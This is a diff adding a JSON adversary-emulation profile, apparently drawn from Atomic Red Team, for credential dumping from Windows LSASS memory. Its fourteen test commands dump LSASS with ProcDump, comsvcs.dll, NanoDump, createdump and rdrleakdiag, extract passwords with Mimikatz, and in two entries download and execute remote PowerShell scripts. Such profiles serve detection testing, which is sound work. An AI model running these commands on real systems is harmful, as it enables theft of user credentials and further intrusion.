@@ -1,0 +1,140 @@
+{
+  "profile_id": "profile_t1003_001",
+  "name": "T1003.001: OS Credential Dumping: LSASS Memory",
+  "tactical_phase": "Credential Access",
+  "source": "Automated ART Bulk Ingestion",
+  "description": "Targeted validation profile for technique T1003.001.",
+  "technique_ids": [
+    "T1003.001"
+  ],
+  "chain_sequence": [
+    1,
+    2,
+    3,
+    4,
+    5,
+    6,
+    7,
+    8,
+    9,
+    10,
+    11,
+    12,
+    13,
+    14
+  ],
+  "test_manifest": [
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe Memory using ProcDump",
+      "auto_generated_guid": "0be2230c-9ab3-4ac2-8826-3199b9a0ebf8",
+      "executor": "command_prompt",
+      "command": "\"#{procdump_exe}\" -accepteula -ma lsass.exe #{output_file}\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe Memory using comsvcs.dll",
+      "auto_generated_guid": "2536dee2-12fb-459a-8c37-971844fa73be",
+      "executor": "powershell",
+      "command": "C:\\Windows\\System32\\rundll32.exe C:\\windows\\System32\\comsvcs.dll, MiniDump (Get-Process lsass).id $env:TEMP\\lsass-comsvcs.dmp full\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe Memory using direct system calls and API unhooking",
+      "auto_generated_guid": "7ae7102c-a099-45c8-b985-4c7a2d05790d",
+      "executor": "command_prompt",
+      "command": "\"#{dumpert_exe}\"\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe Memory using NanoDump",
+      "auto_generated_guid": "dddd4aca-bbed-46f0-984d-e4c5971c51ea",
+      "executor": "command_prompt",
+      "command": "PathToAtomicsFolder\\..\\ExternalPayloads\\nanodump.x64.exe -w \"%temp%\\nanodump.dmp\"\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe Memory using Windows Task Manager",
+      "auto_generated_guid": "dea6c349-f1c6-44f3-87a1-1ed33a59a607",
+      "executor": "manual",
+      "command": ""
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Offline Credential Theft With Mimikatz",
+      "auto_generated_guid": "453acf13-1dbd-47d7-b28a-172ce9228023",
+      "executor": "command_prompt",
+      "command": "#{mimikatz_exe} \"sekurlsa::minidump #{input_file}\" \"sekurlsa::logonpasswords full\" exit\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "LSASS read with pypykatz",
+      "auto_generated_guid": "c37bc535-5c62-4195-9cc3-0517673171d8",
+      "executor": "command_prompt",
+      "command": "\"#{venv_path}\\Scripts\\pypykatz\" live lsa \n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe Memory using Out-Minidump.ps1",
+      "auto_generated_guid": "6502c8f0-b775-4dbd-9193-1298f56b6781",
+      "executor": "powershell",
+      "command": "[Net.ServicePointManager]::SecurityProtocol = [Net.SecurityProtocolType]::Tls12\nNew-Item -Type Directory \"PathToAtomicsFolder\\..\\ExternalPayloads\\\" -ErrorAction Ignore -Force | Out-Null\ntry{ IEX (IWR 'https://github.com/redcanaryco/atomic-red-team/raw/master/atomics/T1003.001/src/Out-Minidump.ps1') -ErrorAction Stop}\ncatch{ $_; exit $_.Exception.Response.StatusCode.Value__}\nget-process lsass | Out-Minidump\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Create Mini Dump of LSASS.exe using ProcDump",
+      "auto_generated_guid": "7cede33f-0acd-44ef-9774-15511300b24b",
+      "executor": "command_prompt",
+      "command": "\"#{procdump_exe}\" -accepteula -mm lsass.exe #{output_file}\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Powershell Mimikatz",
+      "auto_generated_guid": "66fb0bc1-3c3f-47e9-a298-550ecfefacbc",
+      "executor": "powershell",
+      "command": "IEX (New-Object Net.WebClient).DownloadString('#{remote_script}'); Invoke-Mimikatz -DumpCreds\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS with createdump.exe from .Net v5",
+      "auto_generated_guid": "9d0072c8-7cca-45c4-bd14-f852cfa35cf0",
+      "executor": "powershell",
+      "command": "$exePath =  resolve-path \"$env:ProgramFiles\\dotnet\\shared\\Microsoft.NETCore.App\\5*\\createdump.exe\"\n& \"$exePath\" -u -f $env:Temp\\dotnet-lsass.dmp (Get-Process lsass).id\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe using imported Microsoft DLLs",
+      "auto_generated_guid": "86fc3f40-237f-4701-b155-81c01c48d697",
+      "executor": "powershell",
+      "command": "#{xordump_exe} -out #{output_file} -x 0x41\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe using lolbin rdrleakdiag.exe",
+      "auto_generated_guid": "47a539d1-61b9-4364-bf49-a68bc2a95ef0",
+      "executor": "powershell",
+      "command": "if (Test-Path -Path \"$env:SystemRoot\\System32\\rdrleakdiag.exe\") {\n      $binary_path = \"$env:SystemRoot\\System32\\rdrleakdiag.exe\"\n  } elseif (Test-Path -Path \"$env:SystemRoot\\SysWOW64\\rdrleakdiag.exe\") {\n      $binary_path = \"$env:SystemRoot\\SysWOW64\\rdrleakdiag.exe\"\n  } else {\n      $binary_path = \"File not found\"\n      exit 1\n  }\n$lsass_pid = get-process lsass |select -expand id\nif (-not (Test-Path -Path\"$env:TEMP\\t1003.001-13-rdrleakdiag\")) {New-Item -ItemType Directory -Path $env:TEMP\\t1003.001-13-rdrleakdiag -Force} \nwrite-host $binary_path /p $lsass_pid /o $env:TEMP\\t1003.001-13-rdrleakdiag /fullmemdmp /wait 1\n& $binary_path /p $lsass_pid /o $env:TEMP\\t1003.001-13-rdrleakdiag /fullmemdmp /wait 1\nWrite-Host \"Minidump file, minidump_$lsass_pid.dmp can be found inside $env:TEMP\\t1003.001-13-rdrleakdiag directory.\"\n"
+    },
+    {
+      "technique_id": "T1003.001",
+      "technique_name": "OS Credential Dumping: LSASS Memory",
+      "name": "Dump LSASS.exe Memory through Silent Process Exit",
+      "auto_generated_guid": "eb5adf16-b601-4926-bca7-dad22adffb37",
+      "executor": "command_prompt",
+      "command": "PathToAtomicsFolder\\..\\ExternalPayloads\\nanodump.x64.exe --silent-process-exit \"#{output_folder}\"\n"
+    }
+  ]
+}
